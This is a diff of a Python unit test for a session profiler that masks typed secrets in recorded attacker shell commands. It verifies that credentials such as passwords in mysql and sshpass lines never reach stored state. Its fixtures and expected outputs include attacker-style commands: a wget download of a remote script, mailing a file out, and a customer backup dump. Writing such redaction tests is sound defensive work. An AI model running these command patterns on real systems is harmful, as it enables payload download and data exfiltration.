@@ -100,8 +100,26 @@ class JevProfilerTests(unittest.TestCase):
         for typed in ("203.0.113.9", "0123456789abcdef0123456789abcdef", "bob@example.test"):
             self.assertNotIn(typed, state)
         targets = [s["target"] for s in json.loads(state)["steps"]]
-        self.assertEqual(targets[0], "wget http://<ip>/x.sh")
+        self.assertEqual(targets[0], "wget <url>")
+        self.assertEqual(targets[1], "mysql -u <arg> -p<value>")
+        self.assertEqual(targets[2], "mail <email> < <arg>")
         self.assertEqual(targets[3], "/backup/customers_2026-12-05.csv")
+
+    def test_profile_state_never_carries_short_typed_secrets(self):
+        # Short typed values slip past pattern masking, so commands go as shape only.
+        trail = [{"time": "2026-10-01T10:00:05+00:00", "command": "mysql -uadmin -pS3cret -h db shop"},
+                 {"time": "2026-10-01T10:00:06+00:00", "command": "echo hunter2 > notes.txt"},
+                 {"time": "2026-10-01T10:00:07+00:00", "command": "sshpass -p Tr0ub4dor ssh ops@host"},
+                 {"time": "2026-10-01T10:00:08+00:00", "command": "Winter2026!"}]
+        item = {"start": "2026-10-01T10:00:00+00:00", "end": "2026-10-01T10:05:00+00:00",
+                "family": "shell", "protocol": "ssh", "session_id": "x", "trail": trail}
+        state = jev.build_state(item, [])
+        for typed in ("S3cret", "admin", "hunter2", "Tr0ub4dor", "notes.txt", "shop", "Winter2026"):
+            self.assertNotIn(typed, state)
+        targets = [s["target"] for s in json.loads(state)["steps"]]
+        self.assertEqual(targets[0], "mysql -u<value> -p<value> -h <arg> <arg>")
+        self.assertEqual(targets[1], "echo <arg> > <arg>")
+        self.assertEqual(targets[3], "<cmd>")
 
     def test_state_is_bounded(self):
         many = [web_event(i % 60, "/x" * 300, status=404) for i in range(500)]
